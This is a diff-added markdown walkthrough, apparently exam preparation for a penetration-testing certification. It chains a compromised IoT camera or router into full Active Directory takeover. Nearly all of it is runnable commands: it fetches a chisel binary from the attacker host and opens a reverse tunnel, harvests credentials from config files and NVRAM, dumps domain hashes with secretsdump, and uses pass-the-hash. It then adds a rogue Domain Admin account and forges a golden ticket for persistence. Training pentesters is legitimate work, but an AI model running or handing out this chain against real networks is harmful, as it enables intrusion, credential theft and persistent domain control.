@@ -1,0 +1,194 @@
+🧠 SCENARIO
+
+You compromised an IoT device (camera/router) and got a shell.
+
+Now:
+
+🟩 IoT Device IP → 192.168.10.5
+🟩 Internal Network → 192.168.10.0/24
+🟩 Domain Controller → 192.168.10.10
+🟥 Your Kali → 10.10.10.1
+
+🎯 Goal:
+
+Pivot from IoT
+Enumerate AD
+Get Domain Admin
+🔹 PHASE 1: Confirm Foothold
+🟩 Run on: IoT Device (Shell)
+
+whoami
+
+👉 Confirm access (likely root)
+
+ip a
+
+👉 Find internal network
+
+route -n
+
+👉 Confirm reachable subnet
+
+🔥 KEY MOMENT
+
+👉 You now see:
+
+192.168.10.0/24
+
+🧠 This is your pivot network
+
+🔹 PHASE 2: Transfer Pivot Tool (CHISEL)
+🟥 Run on: Kali (Attacker)
+
+chisel server -p 8000 --reverse
+
+🟩 Run on: IoT Device
+🔥 Download Chisel
+
+wget http://10.10.10.1/chisel
+
+🔥 Make Executable
+
+chmod +x chisel
+
+🔥 Start Tunnel
+
+./chisel client 10.10.10.1:8000 R:1080:socks
+
+🎯 RESULT
+
+👉 SOCKS proxy created:
+
+127.0.0.1:1080 (on Kali)
+🔹 PHASE 3: Configure Proxychains
+🟥 Run on: Kali
+
+nano /etc/proxychains.conf
+
+Add:
+
+socks5 127.0.0.1 1080
+
+🔹 PHASE 4: Internal Network Scan
+🟥 Run on: Kali
+🔍 Scan Internal Network
+
+proxychains nmap -sT -Pn 192.168.10.0/24
+
+🎯 You Find:
+192.168.10.10 → Domain Controller
+192.168.10.20 → File Server
+🔹 PHASE 5: SMB Enumeration
+🟥 Run on: Kali
+
+proxychains crackmapexec smb 192.168.10.0/24
+
+🎯 Output Example
+SMB Signing: Disabled
+Domain: CORP.LOCAL
+
+👉 Now you KNOW domain name
+
+🔹 PHASE 6: Credential Hunting (IoT → GOLD 🔥)
+🟩 Run on: IoT Device
+🔍 Check Config Files
+
+grep -r "user" /etc/
+
+🔍 Check NVRAM
+
+nvram show | grep pass
+
+🎯 Example Found:
+backup_user=corp\svc_backup
+backup_pass=P@ssw0rd!
+🔥 THIS IS YOUR ENTRY INTO AD
+🔹 PHASE 7: Validate Credentials
+🟥 Run on: Kali
+
+proxychains crackmapexec smb 192.168.10.10 -u svc_backup -p 'P@ssw0rd!'
+
+🎯 Result
+[+] Login SUCCESS
+🔹 PHASE 8: Dump Credentials
+🟥 Run on: Kali
+
+proxychains impacket-secretsdump CORP.LOCAL/svc_backup:'P@ssw0rd!'@192.168.10.10
+
+🎯 Output
+NTLM hashes
+Administrator hash
+🔥 CRITICAL MOMENT
+
+You now have:
+
+Administrator NTLM HASH
+🔹 PHASE 9: Pass-the-Hash
+🟥 Run on: Kali
+
+proxychains impacket-psexec CORP.LOCAL/Administrator@192.168.10.10 -hashes :HASH
+
+🎯 Result
+C:\Windows\system32>
+
+👉 You are Domain Admin
+
+🔹 PHASE 10: Full Domain Control
+🟩 Run on: Domain Controller
+🔥 Dump All Users
+
+net user /domain
+
+🔥 Add Admin User
+
+net user hacker Pass123 /add /domain
+
+net group "Domain Admins" hacker /add
+
+🔹 PHASE 11: Persistence
+🟩 Run on: DC
+🔥 Golden Ticket
+
+(Back on Kali)
+
+impacket-ticketer -nthash HASH -domain CORP.LOCAL -domain-sid SID Administrator
+
+export KRB5CCNAME=Administrator.ccache
+
+impacket-psexec CORP.LOCAL/Administrator@192.168.10.10 -k -no-pass
+
+🧠 FULL ATTACK FLOW
+IoT Shell → Extract Creds → Pivot (Chisel)
+→ Proxychains → Internal Scan
+→ SMB Login → Secretsdump → Hash
+→ Pass-the-Hash → Domain Admin
+🔥 WHAT EXAMINER IS TESTING
+Stage	Skill
+IoT exploit	Firmware/Web
+Pivot	Chisel
+Internal scan	Proxychains
+Credential reuse	CME
+AD attack	Impacket
+Privilege escalation	Pass-the-Hash
+⚠️ COMMON FAILURES
+
+❌ Not checking IoT configs
+❌ Not pivoting correctly
+❌ Wrong proxychains config
+❌ Not using -sT scan
+❌ Ignoring service accounts
+
+💡 REAL CPENT STRATEGY
+
+👉 IoT is NOT the goal
+👉 It’s the ENTRY POINT to AD
+
+🔥 FINAL GOLD RULE
+
+🧠 If you compromise IoT:
+
+❗ ALWAYS assume it has:
+
+Stored credentials
+Internal access
+Weak configs
